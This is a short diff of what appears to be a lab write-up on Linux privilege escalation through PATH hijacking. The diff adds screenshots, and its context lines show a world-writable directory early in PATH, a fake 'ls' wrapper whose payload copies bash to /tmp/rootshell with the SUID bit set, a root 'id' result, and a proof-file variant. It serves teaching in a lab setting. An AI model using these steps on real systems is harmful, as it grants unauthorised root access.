@@ -13,6 +13,9 @@ echo $PATH                        # /opt/lab/bin:…
 ls -ld /opt/lab/bin               # writable by me, early in PATH
 drwxrwxrwx 2 root root 4096 Mar  5 09:12 /opt/lab/bin
 ```
+<img width="921" height="192" alt="image" src="https://github.com/user-attachments/assets/e8d4b949-ff4f-4be0-8cb9-2939fa77dd76" />
+
+***
 
 | Command | Output | 
 | - | - | 
@@ -33,6 +36,7 @@ exec /usr/bin/ls "$@"
 EOF
 chmod +x /opt/lab/bin/ls
 ```
+<img width="466" height="153" alt="image" src="https://github.com/user-attachments/assets/f231130b-876a-461d-8af9-76792b09e805" />
 
 * Line 2 - the same single-shot payload: copy bash to /tmp/rootshell and set its SUID bit.
 
@@ -48,6 +52,7 @@ chmod +x /opt/lab/bin/ls
 id                   # uid=0(root)
 uid=0(root) gid=0(root) groups=0(root)
 ```
+<img width="654" height="107" alt="image" src="https://github.com/user-attachments/assets/5a8a6725-383d-457d-872f-8a5bf6eddbb1" />
 
 * A fire-and-forget payload also works here: id > /tmp/pwned_7 on line 2 leaves a root-owned proof file when root's shell next runs ls.
 
